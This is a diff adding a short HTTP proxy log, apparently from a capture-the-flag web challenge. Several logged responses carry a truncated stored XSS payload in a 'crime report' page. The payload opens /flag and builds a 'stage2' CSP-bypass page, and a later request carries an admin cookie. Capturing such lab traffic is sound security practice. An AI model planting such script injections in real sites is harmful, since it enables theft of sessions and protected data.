@@ -1,0 +1,6 @@
+[2026-12-22T14:50:11.749Z] HTTP logging proxy listening on http://127.0.0.1:8087 -> 127.0.0.1:8083
+[2026-12-22T14:50:37.233Z] POST /report -> 302 | reqBody=764B | CSP=default-src 'none'; script-src 'unsafe-inline' | Cookie=- | body="Found. Redirecting to /report/510092ed-1d04-4a4b-a8a9-4d48bc873a15"
+[2026-12-22T14:50:37.265Z] GET /report/510092ed-1d04-4a4b-a8a9-4d48bc873a15 -> 200 | reqBody=0B | CSP=default-src 'none'; script-src 'unsafe-inline' | Cookie=- | body="<h2>crime report</h2><script>const w=window.open('/flag');w.onload=()=>{const html='<!doctype html><meta charset="utf-8"><title>stage2</title><h3>CSP bypass - s"
+[2026-12-22T14:50:37.273Z] GET /flag -> 400 | reqBody=0B | CSP=default-src 'none'; script-src 'unsafe-inline' | Cookie=- | body="you have to POST the flag this time >:)"
+[2026-12-22T14:50:37.457Z] GET /report/510092ed-1d04-4a4b-a8a9-4d48bc873a15 -> 200 | reqBody=0B | CSP=default-src 'none'; script-src 'unsafe-inline' | Cookie=adminpw=<redacted> | body="<h2>crime report</h2><script>const w=window.open('/flag');w.onload=()=>{const html='<!doctype html><meta charset="utf-8"><title>stage2</title><h3>CSP bypass - s"
+[2026-12-22T14:50:37.511Z] GET /flag -> 400 | reqBody=0B | CSP=default-src 'none'; script-src 'unsafe-inline' | Cookie=adminpw=<redacted> | body="you have to POST the flag this time >:)"
